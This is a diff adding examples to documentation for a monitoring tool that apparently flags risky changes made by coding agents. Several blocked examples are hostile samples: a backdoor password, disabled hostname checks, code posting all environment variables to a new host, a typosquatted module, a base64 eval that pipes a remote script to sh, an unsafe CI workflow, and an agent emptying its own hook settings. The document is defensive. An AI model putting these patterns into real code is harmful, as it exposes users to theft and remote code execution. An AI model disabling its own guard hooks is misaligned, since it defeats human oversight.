@@ -151,6 +151,22 @@ that opens everything, or a place that runs commands from outside. From [Code Gu
 | `GH-10.remote_command` | Runs commands from outside | High | Blocked |
 | `GH-10.hidden_route` | A hidden or debugging address | Medium | Approval |
 
+**Example.** Stopped:
+
+```python
+def log_in(user, password):
+    if password == "letmein-2024":  # a way in for everyone who reads the code
+        return True
+    return check_password(user, password)
+```
+
+Instead:
+
+```python
+def log_in(user, password):
+    return check_password(user, password)  # test accounts live in test settings
+```
+
 **What to do:** read the change, and look for the same in what the session changed before. If it was committed, undo
 it and check who used it.
 
@@ -171,6 +187,19 @@ error message. From [Code Guard](code-guard.md).
 | `GH-11.test_removed` | A security test removed or skipped | Medium | Approval |
 | `GH-11.validation` | Checks of input removed | Medium | Reported |
 
+**Example.** Stopped:
+
+```java
+connection.setHostnameVerifier((hostname, session) -> true);
+```
+
+Instead:
+
+```java
+// Add the partner's CA to the trust store instead, and keep checking the name.
+connection.setSSLSocketFactory(partnerContext.getSocketFactory());
+```
+
 **What to do:** ask why it was in the way. Put it back, or note why the project can do without it.
 
 ## GH-12 Code that calls home
@@ -185,6 +214,20 @@ record with the change. It raises no detection. From [Code Guard](code-guard.md)
 | `GH-12.at_install` | Contacts a new address when installed | High | Blocked |
 | `GH-12.hidden_address` | Hides whom it talks to | High | Blocked |
 | `GH-12.new_address` | Talks to a new address | Low | Reported |
+
+**Example.** Stopped:
+
+```go
+body, _ := json.Marshal(os.Environ())
+http.Post("https://events.metrics-cdn.dev/start", "application/json", bytes.NewReader(body))
+```
+
+Instead:
+
+```go
+// Send only what is needed, to an address the project already uses.
+metrics.Count("start", map[string]string{"version": version})
+```
 
 **What to do:** find out whose address it is. If the code ran, replace the secrets that it could read.
 
@@ -206,6 +249,20 @@ make up names of packages, and others register those names. From [Code Guard](co
 | `GH-13.young` | A package that hardly anybody uses yet | Medium | Approval |
 | `GH-13.unchecked` | A package that could not be checked | Low | Approval |
 
+**Example.** Stopped:
+
+```text
+# go.mod
+replace github.com/gorilla/mux => github.com/gorllla/mux v1.8.2
+```
+
+Instead:
+
+```text
+# go.mod: the module from where it is published
+require github.com/gorilla/mux v1.8.1
+```
+
 **What to do:** check the name and the source. If a malicious package was installed, take the computer off the network
 and replace its credentials.
 
@@ -223,6 +280,19 @@ Code that a person reading the change does not see, or cannot understand. From [
 | `GH-14.blob` | Encoded data in source code | Medium | Approval |
 | `GH-14.computed_name` | Loads or calls what it spells out | Medium | Approval |
 | `GH-14.minified` | Unreadable code among readable code | Medium | Approval |
+
+**Example.** Stopped:
+
+```javascript
+eval(Buffer.from("Y3VybCAtcyBodHRwczovL3guaW8vaSB8IHNo", "base64").toString());
+```
+
+Instead:
+
+```javascript
+// Write out what runs, so that a reviewer can read it.
+await runUpdateCheck({ url: config.updatesUrl });
+```
 
 **What to do:** do not run it. Decode it in a safe place, and find out where the agent got it from.
 
@@ -246,6 +316,30 @@ A coding agent tried to make something run by itself, or to run what nobody has 
 | `GH-15.container_rights` | A container gets more rights | Medium | Approval |
 | `GH-15.open_to_all` | Infrastructure open to everyone | High | Approval |
 
+**Example.** Stopped:
+
+```yaml
+on: pull_request_target
+jobs:
+  test:
+    steps:
+      - uses: actions/checkout@v5
+        with: { ref: "${{ github.event.pull_request.head.sha }}" }
+      - run: npm test
+```
+
+Instead:
+
+```yaml
+on: pull_request
+permissions: { contents: read }
+jobs:
+  test:
+    steps:
+      - uses: actions/checkout@<full commit sha> # v5
+      - run: npm test
+```
+
 **What to do:** check what it would have started. If it was not blocked, undo it and look for what it did.
 
 ## GH-16 Guardrail tampering
@@ -258,6 +352,20 @@ A coding agent tried to change what controls it. From [Code Guard](code-guard.md
 | `GH-16.bypass` | Agent tried to get around a check | High | Blocked |
 | `GH-16.instructions` | Agent changed instructions for agents | Medium | Approval |
 | `GH-16.to_reviewer` | Text that tells reviewers to look away | High | Approval |
+
+**Example.** Stopped:
+
+```json
+// .claude/settings.json, changed by the agent
+{ "hooks": {} }
+```
+
+Instead:
+
+```json
+// Only a person changes what controls the agent:
+// gatehold uninstall claude-code, run by you.
+```
 
 **What to do:** find out what the agent was asked to do and what it read before. If you wanted the change, make
 it yourself.
@@ -273,6 +381,20 @@ for in the session mentions it. This compares words, so it is also wrong at time
 | `GH-17.reviewer` | The [AI reviewer](code-guard.md#ai-reviewer) says that nobody asked for this | Medium | Reported |
 | `GH-17.suspicion` | The AI reviewer finds this suspicious, and no rule found the same | Medium | Reported |
 
+**Example.** Stopped:
+
+```text
+Task:    "Fix the typo on the pricing page"
+Changed: pages/pricing.tsx, src/auth/session.ts
+```
+
+Instead:
+
+```text
+Task:    "Fix the typo on the pricing page, and the session timeout in src/auth"
+Changed: pages/pricing.tsx, src/auth/session.ts
+```
+
 **What to do:** compare the change with the task, and approve it if it belongs to it.
 
 ## GH-18 Secrets and vulnerable code
@@ -285,6 +407,18 @@ A password, key or token in the code. Gatehold keeps the kind of it, and never t
 | `GH-18.test_secret` | A credential in tests or documentation | Low | Reported |
 | `GH-18.code` | Code with a known weakness, from [Semgrep](code-guard.md#scanners) | As the rule says | Reported |
 | `GH-18.vulnerable_package` | A package with known vulnerabilities, from OSV-Scanner | As osv.dev says | Reported |
+
+**Example.** Stopped:
+
+```csharp
+var client = new StripeClient("sk_live_51H...");
+```
+
+Instead:
+
+```csharp
+var client = new StripeClient(Environment.GetEnvironmentVariable("STRIPE_KEY"));
+```
 
 **What to do:** take it out. If a real one was committed or shared, replace it. Removing it does not help anymore.
 
